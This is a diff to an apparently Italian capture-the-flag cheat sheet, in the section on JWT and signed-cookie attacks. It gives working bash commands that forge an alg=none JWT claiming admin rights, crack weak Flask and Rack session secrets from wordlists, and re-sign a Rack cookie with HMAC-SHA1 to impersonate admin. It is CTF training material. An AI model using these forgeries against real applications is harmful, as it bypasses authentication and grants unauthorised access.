@@ -361,15 +361,30 @@ curl -sk "$U/.git/logs/HEAD"
 
 ## 12. JWT / cookie firmato
 
-**Quando:** token `eyJ...` (JWT) o cookie con `--<hmac>` (Rack) / `.` (Flask). Il blocco forgia un
-JWT `alg=none` (firma vuota) con `admin=true`. Se il server vuole una firma vera ma il secret è
-debole: `jwt_tool -C -d /usr/share/dict/words <token>` (JWT) oppure
-`flask-unsign --unsign --wordlist ...` e poi `--sign --cookie "{'admin':True}" --secret <trovato>`.
+**Quando:** token `eyJ...` (JWT) o cookie con `--<hmac>` (Rack/Rails) / `payload.ts.sig` (Flask).
+
+**Automatico, senza tool esterni:** il solver cracca il secret da wordlist e riforgia la
+sessione (admin/ruolo) in stdlib. Se hai l'allegato, `source` passa il secret al forge:
+
+```bash
+./solver source ./allegato.zip        # pesca SECRET_KEY/secret dal sorgente
+./solver cookie "$U/"                  # cracca Rack/Flask e forgia la sessione -> flag
+```
+
+A mano — **JWT** `alg=none` (firma vuota):
 
 ```bash
 H=$(echo -n '{"alg":"none","typ":"JWT"}' | base64 -w0 | tr '+/' '-_' | tr -d '=')
 B=$(echo -n '{"admin":true,"user":"admin"}' | base64 -w0 | tr '+/' '-_' | tr -d '=')
 curl -sk -H "Authorization: Bearer $H.$B." "$U/" | grep -aoE 'flag\{[^}]*\}'
+```
+
+A mano — **Rack** `data--hmac` (SHA1) col secret trovato (`S`): ri-firma un payload a tua scelta.
+
+```bash
+S='secret_trovato'; D=$(printf '%s' '{"user":"admin"}' | base64 -w0)
+SIG=$(printf '%s' "$D" | openssl dgst -sha1 -hmac "$S" | awk '{print $2}')
+curl -sk -b "rack.session=$D--$SIG" "$U/" | grep -aoE 'flag\{[^}]*\}'
 ```
 
 ## 13. Timing (confronto char-by-char)
